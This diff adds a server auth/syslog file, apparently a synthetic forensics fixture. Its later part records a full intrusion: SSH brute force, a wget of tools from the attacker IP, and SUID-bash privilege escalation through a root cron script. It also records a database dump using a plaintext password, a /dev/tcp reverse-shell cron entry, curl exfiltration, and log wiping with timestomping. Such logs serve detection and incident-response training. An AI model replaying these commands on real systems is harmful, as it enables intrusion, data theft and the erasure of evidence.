@@ -1,0 +1,72 @@
+Jun 08 04:00:01 srv-web-01 CRON[1001]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 04:00:02 srv-web-01 health_check[1002]: All services OK: nginx=running sshd=running ufw=active
+Jun 08 04:15:22 srv-web-01 sshd[1050]: Failed password for invalid user root from 103.45.12.9 port 33912 ssh2
+Jun 08 04:15:25 srv-web-01 sshd[1051]: Failed password for invalid user admin from 103.45.12.9 port 33914 ssh2
+Jun 08 04:15:28 srv-web-01 sshd[1052]: Disconnected from invalid user admin 103.45.12.9 port 33914 [preauth]
+Jun 08 04:30:01 srv-web-01 CRON[1101]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 05:00:01 srv-web-01 CRON[1201]: (root) CMD (/usr/local/bin/backup.sh)
+Jun 08 05:00:45 srv-web-01 backup[1202]: Backup completed: /backup/srv-web-01-20260608_0500.tar.gz
+Jun 08 05:12:33 srv-web-01 sshd[1250]: Accepted publickey for deploy from 10.0.0.15 port 55211 ssh2
+Jun 08 05:12:33 srv-web-01 sshd[1250]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+Jun 08 05:15:05 srv-web-01 sudo[1260]:   deploy : TTY=pts/0 ; PWD=/var/www ; USER=root ; COMMAND=/bin/systemctl restart nginx
+Jun 08 05:16:12 srv-web-01 sshd[1250]: pam_unix(sshd:session): session closed for user deploy
+Jun 08 06:00:01 srv-web-01 CRON[1301]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 06:45:11 srv-web-01 sshd[1401]: Failed password for invalid user test from 89.122.43.10 port 44812 ssh2
+Jun 08 06:45:13 srv-web-01 sshd[1402]: Failed password for invalid user pi from 89.122.43.10 port 44813 ssh2
+Jun 08 07:00:01 srv-web-01 CRON[1501]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 08:30:15 srv-web-01 sshd[1601]: Accepted publickey for admin from 10.0.0.5 port 49112 ssh2
+Jun 08 08:30:15 srv-web-01 sshd[1601]: pam_unix(sshd:session): session opened for user admin by (uid=0)
+Jun 08 08:45:00 srv-web-01 sshd[1601]: pam_unix(sshd:session): session closed for user admin
+Jun 08 09:00:01 srv-web-01 CRON[1701]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 10:12:05 srv-web-01 sshd[1801]: Failed password for invalid user oracle from 218.99.11.2 port 51111 ssh2
+Jun 08 10:12:07 srv-web-01 sshd[1802]: Failed password for invalid user postgres from 218.99.11.2 port 51112 ssh2
+Jun 08 11:00:01 srv-web-01 CRON[1901]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 11:05:01 srv-web-01 CRON[1951]: (root) CMD (/usr/local/bin/backup.sh)
+Jun 08 12:00:01 srv-web-01 CRON[2001]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 13:00:01 srv-web-01 CRON[2101]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 13:55:10 srv-web-01 sshd[3001]: Failed password for invalid user root from 198.51.100.23 port 38111 ssh2
+Jun 08 13:55:12 srv-web-01 sshd[3002]: Failed password for invalid user admin from 198.51.100.23 port 38112 ssh2
+Jun 08 13:55:14 srv-web-01 sshd[3003]: Failed password for invalid user test from 198.51.100.23 port 38113 ssh2
+Jun 08 13:55:16 srv-web-01 sshd[3004]: Failed password for invalid user guest from 198.51.100.23 port 38114 ssh2
+Jun 08 13:55:18 srv-web-01 sshd[3005]: Failed password for invalid user user from 198.51.100.23 port 38115 ssh2
+Jun 08 13:55:20 srv-web-01 sshd[3006]: Failed password for invalid user webmaster from 198.51.100.23 port 38116 ssh2
+Jun 08 13:55:22 srv-web-01 sshd[3007]: Failed password for invalid user info from 198.51.100.23 port 38117 ssh2
+Jun 08 13:55:24 srv-web-01 sshd[3008]: Failed password for invalid user support from 198.51.100.23 port 38118 ssh2
+Jun 08 13:55:26 srv-web-01 sshd[3009]: Failed password for invalid user ubuntu from 198.51.100.23 port 38119 ssh2
+Jun 08 13:55:28 srv-web-01 sshd[3010]: Failed password for invalid user mysql from 198.51.100.23 port 38120 ssh2
+Jun 08 13:55:30 srv-web-01 sshd[3011]: Failed password for backup from 198.51.100.23 port 38121 ssh2
+Jun 08 13:55:32 srv-web-01 sshd[3012]: Failed password for backup from 198.51.100.23 port 38122 ssh2
+Jun 08 13:55:34 srv-web-01 sshd[3013]: Failed password for backup from 198.51.100.23 port 38123 ssh2
+Jun 08 13:55:36 srv-web-01 sshd[3014]: Failed password for backup from 198.51.100.23 port 38124 ssh2
+Jun 08 13:55:38 srv-web-01 sshd[3015]: Failed password for backup from 198.51.100.23 port 38125 ssh2
+Jun 08 13:55:40 srv-web-01 sshd[3016]: Failed password for backup from 198.51.100.23 port 38126 ssh2
+Jun 08 13:55:42 srv-web-01 sshd[3017]: Accepted password for backup from 198.51.100.23 port 38127 ssh2
+Jun 08 13:55:42 srv-web-01 sshd[3017]: pam_unix(sshd:session): session opened for user backup by (uid=0)
+Jun 08 13:56:01 srv-web-01 bash[3020]: backup: whoami
+Jun 08 13:56:05 srv-web-01 bash[3021]: backup: id
+Jun 08 13:56:12 srv-web-01 bash[3022]: backup: uname -a
+Jun 08 13:56:18 srv-web-01 bash[3023]: backup: cat /etc/passwd
+Jun 08 13:56:25 srv-web-01 bash[3024]: backup: find / -perm -4000 -type f 2>/dev/null
+Jun 08 13:57:10 srv-web-01 bash[3030]: backup: wget http://198.51.100.23:8080/tools.tar.gz -O /tmp/tools.tar.gz
+Jun 08 13:57:15 srv-web-01 bash[3031]: backup: tar xzf /tmp/tools.tar.gz -C /tmp/
+Jun 08 13:57:20 srv-web-01 bash[3032]: backup: chmod +x /tmp/linpeas.sh
+Jun 08 13:57:22 srv-web-01 bash[3033]: backup: /tmp/linpeas.sh > /tmp/scan_results.txt
+Jun 08 14:00:01 srv-web-01 CRON[3101]: (root) CMD (/usr/local/bin/health_check.sh)
+Jun 08 14:02:15 srv-web-01 bash[3150]: backup: cat /tmp/scan_results.txt | grep -i "password"
+Jun 08 14:02:45 srv-web-01 bash[3151]: backup: cat /var/www/html/config.php
+Jun 08 14:03:10 srv-web-01 bash[3152]: backup: mysql -u root -pS3cr3tDBp4ss webshop -e "SELECT * FROM users LIMIT 10"
+Jun 08 14:04:05 srv-web-01 bash[3155]: backup: mysqldump -u root -pS3cr3tDBp4ss webshop > /tmp/db_dump.sql
+Jun 08 14:05:12 srv-web-01 bash[3160]: backup: echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /usr/local/bin/backup.sh
+Jun 08 14:06:01 srv-web-01 CRON[3201]: (root) CMD (/usr/local/bin/backup.sh)
+Jun 08 14:06:05 srv-web-01 bash[3205]: backup: /tmp/rootbash -p
+Jun 08 14:06:10 srv-web-01 bash[3205]: backup: whoami
+Jun 08 14:06:15 srv-web-01 bash[3205]: backup: (crontab -l -u root; echo "*/5 * * * * /bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1") | crontab -u root
+Jun 08 14:07:22 srv-web-01 bash[3210]: backup: curl -s http://198.51.100.23:8080/upload.php -F "file=@/tmp/db_dump.sql"
+Jun 08 14:08:15 srv-web-01 bash[3215]: backup: history -c
+Jun 08 14:08:18 srv-web-01 bash[3216]: backup: > /var/log/auth.log
+Jun 08 14:08:20 srv-web-01 bash[3217]: backup: rm -f /tmp/rootbash
+Jun 08 14:08:25 srv-web-01 bash[3218]: backup: touch -t 202606081200 /usr/local/bin/backup.sh
+Jun 08 14:09:01 srv-web-01 sshd[3017]: pam_unix(sshd:session): session closed for user backup
+Jun 08 14:10:01 srv-web-01 CRON[3301]: (root) CMD (/bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1)
+Jun 08 14:15:01 srv-web-01 CRON[3401]: (root) CMD (/bin/bash -i >& /dev/tcp/198.51.100.23/4444 0>&1)
+Jun 08 15:00:01 srv-web-01 CRON[3501]: (root) CMD (/usr/local/bin/health_check.sh)
